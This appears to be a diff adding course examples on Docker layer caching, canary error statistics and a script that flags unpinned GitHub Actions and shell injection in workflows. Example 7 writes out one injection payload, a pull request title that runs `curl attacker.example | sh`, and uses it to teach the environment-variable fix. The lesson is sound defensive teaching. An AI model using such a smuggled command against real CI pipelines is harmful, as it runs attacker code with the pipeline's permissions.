@@ -63,3 +63,124 @@ after the fix: ['deploy']
 | Eval gate | pass, report attached |
 
 **Scenario.** *Complaints start at 14:20.* The record shows what changed at 13:55: the image, one prompt and the config, not the model or the index. Start with the prompt.
+
+## Example 5. Which steps run again?
+
+Chidi changes one line in `app/server.py`, then someone bumps a library in `requirements.txt`. The same two changes go through two Dockerfiles: the quick one that copies everything first, and the careful one that copies `requirements.txt` first (lesson 2, exercise 5).
+
+```python
+def rebuilt(lines, changed):
+    """Step numbers that run again: a COPY of a changed file, and everything after it."""
+    out, dirty = [], False
+    for n, line in enumerate(lines, start=1):
+        keyword, *words = line.split()
+        if keyword == "COPY" and not dirty:
+            srcs = words[:-1]
+            dirty = any(s == "." or f == s or f.startswith(s.rstrip("/") + "/") for s in srcs for f in changed)
+        if dirty:
+            out.append(n)
+    return out
+
+
+quick = ["FROM python:3.12.8-slim", "COPY . .", "RUN pip install -r requirements.txt", "USER 10001"]
+careful = ["FROM python:3.12.8-slim", "COPY requirements.txt .", "RUN pip install -r requirements.txt",
+           "COPY app/ ./app/", "USER 10001"]
+seconds = {"FROM": 5, "COPY": 1, "RUN": 180, "USER": 0}
+
+for name, lines in (("quick", quick), ("careful", careful)):
+    for change in ({"app/server.py"}, {"requirements.txt"}):
+        steps = rebuilt(lines, change)
+        cost = sum(seconds[lines[n - 1].split()[0]] for n in steps)
+        print(f"{name:8} {sorted(change)[0]:17} reruns steps {steps}: {cost} s")
+```
+
+It prints:
+
+```text
+quick    app/server.py     reruns steps [2, 3, 4]: 181 s
+quick    requirements.txt  reruns steps [2, 3, 4]: 181 s
+careful  app/server.py     reruns steps [4, 5]: 1 s
+careful  requirements.txt  reruns steps [2, 3, 4, 5]: 182 s
+```
+
+**Scenario.** *"Why does every build take three minutes?"* With the quick order, a one-line code change reinstalls every library. With the careful order, the same change costs one second, and only a real change of dependencies pays for the install.
+
+*What if* the team also copies `tests/` and `.git` into the image? With `COPY . .`, every commit changes `.git`, so the cache is always broken. A `.dockerignore` keeps such files out of the build.
+
+## Example 6. Is two errors in sixty evidence?
+
+The canary from example 3, with the counts behind its percentages. For each checkpoint: the gap between the two error rates, and the two-proportion z score (exercise 8), which says how many "standard errors" wide the gap is.
+
+```python
+import math
+
+
+def z_score(base, canary):
+    (e1, n1), (e2, n2) = base, canary
+    p = (e1 + e2) / (n1 + n2)
+    return (e2 / n2 - e1 / n1) / math.sqrt(p * (1 - p) * (1 / n1 + 1 / n2))
+
+
+checkpoints = [("1", (6, 1140), (2, 60)), ("2", (38, 7600), (3, 400)), ("3", (57, 11400), (3, 600))]
+for time, base, canary in checkpoints:
+    gap = canary[0] / canary[1] - base[0] / base[1]
+    print(f"checkpoint {time}: canary {canary[0]}/{canary[1]}  gap {gap:+.2%}  z {z_score(base, canary):.2f}")
+
+n = math.ceil(2 * 2 ** 2 * 0.01 * 0.99 / 0.01 ** 2)
+print("requests to see a 1-point rise from 0.5%:", n)
+```
+
+It prints:
+
+```text
+checkpoint 1: canary 2/60  gap +2.81%  z 2.60
+checkpoint 2: canary 3/400  gap +0.25%  z 0.68
+checkpoint 3: canary 3/600  gap +0.00%  z 0.00
+requests to see a 1-point rise from 0.5%: 792
+```
+
+**Scenario.** *"The z score is 2.6 at checkpoint 1, so we must roll back."* The z score assumes there are enough errors to average over, and 2 errors are not enough: one more or one fewer changes the picture completely. That is why the judge waits for about 500 requests, close to the number on the last line. By checkpoint 3 the gap has disappeared, and the canary is promoted.
+
+*What if* a new release crashes on every tenth request? Then the gap is 10 points, and 50 requests are plenty. This is what the separate emergency rule (at least 50 requests and more than 5% errors) is for.
+
+## Example 7. Reading a workflow like an attacker
+
+Lesson 4 says: pin third-party actions to a full commit SHA, and never paste untrusted text into a shell command. A few lines of Python find both in a workflow (exercise 7 does the full version).
+
+```python
+import re
+
+workflow = """permissions:
+  contents: read
+jobs:
+  deploy:
+    steps:
+      - uses: actions/checkout@v4
+      - uses: some-org/setup-cloud@v2
+      - uses: some-org/setup-cloud@8f4b7f84864484a7bf31766abe9204da3cbe65b3  # v2.1.0
+      - run: echo "Deploying ${{ github.event.pull_request.title }}"
+"""
+for n, line in enumerate(workflow.splitlines(), start=1):
+    m = re.search(r"uses:\s*(\S+)", line)
+    if m:
+        name, _, version = m.group(1).partition("@")
+        owner = name.split("/")[0]
+        pinned = re.fullmatch(r"[0-9a-f]{40}", version) is not None
+        ok = pinned or owner in ("actions", "github")
+        print(f"line {n}: {name:22} {'ok' if ok else 'PIN IT: a tag can be moved'}")
+    if "${{ github.event" in line and "run:" in line:
+        print(f"line {n}: untrusted text pasted into a shell command")
+```
+
+It prints:
+
+```text
+line 6: actions/checkout       ok
+line 7: some-org/setup-cloud   PIN IT: a tag can be moved
+line 8: some-org/setup-cloud   ok
+line 9: untrusted text pasted into a shell command
+```
+
+**Scenario.** *A pull request titled `x"; curl attacker.example | sh; echo "`.* Line 9 pastes the title into the shell, and the shell runs it, with the deploy job's permissions. Pass the title through an environment variable (`env: TITLE: ${{ github.event.pull_request.title }}`) and use `"$TITLE"` in the command, so it stays text.
+
+*What if* the owner of `some-org/setup-cloud` moves the `v2` tag to new code tomorrow? Line 7 runs it without any review. Line 8 keeps running exactly the commit you read, and the comment still says which version it is.
